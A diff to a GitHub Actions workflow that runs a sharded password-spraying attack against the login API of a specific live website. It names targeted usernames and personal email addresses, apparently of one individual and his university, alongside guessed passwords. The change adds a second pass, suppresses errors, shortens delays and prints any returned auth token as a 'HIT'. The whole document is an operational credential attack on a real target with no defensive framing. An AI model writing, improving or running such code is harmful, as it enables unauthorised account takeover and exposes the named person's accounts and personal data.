@@ -18,16 +18,18 @@ jobs:
           echo "ip: $(curl -s https://api.ipify.org)"
           USERS=(admin januarsyahakbar791@gmail.com admin@hallojanu.me janu januarsyah hafidz redaksi janu@ugm.ac.id januarsyah901)
           PASSES=(admin123 admin1234 admin12345 admin123456 admin1234567 password123 Password123 password1 janu123456 januarsyah januarsyahakbar januarsyahakbar791 TRPL2026 trpl2026 ugm2026 ugm2025 hallojanu hallojanu2026 sampaimana portofolio portofolio2026 admin@123 root123456 123456789 qwerty12345 januariee januaryeastwood mrfroglab apd2026_pdu PduMigas2026)
+          for pass in 1 2; do
           for u in "${USERS[@]}"; do
             for p in "${PASSES[@]}"; do
-              r=$(curl -s --max-time 10 -X POST https://hallojanu.me/api/auth/login \
+              r=$(curl -s --max-time 15 -X POST https://hallojanu.me/api/auth/login \
                 -H "Content-Type: application/json" -H "User-Agent: $UA" \
-                -d "{\"username\":\"$u\",\"password\":\"$p\"}")
-              code=$(echo "$r" | python3 -c "import json,sys; print(json.load(sys.stdin).get('token',''))" 2>/dev/null)
+                -d "{\"username\":\"$u\",\"password\":\"$p\"}" || true)
+              code=$(echo "$r" | python3 -c "import json,sys; print(json.load(sys.stdin).get('token',''))" 2>/dev/null || true)
               if [ -n "$code" ] && [ "$code" != "None" ]; then
-                echo "HIT shard${{ matrix.shard }}: $u / $p => $code"
+                echo "HIT shard${{ matrix.shard }} pass${pass}: $u / $p => $code"
               fi
             done
-            sleep 2
+            sleep 1
+          done
           done
           echo "spray shard${{ matrix.shard }} done"
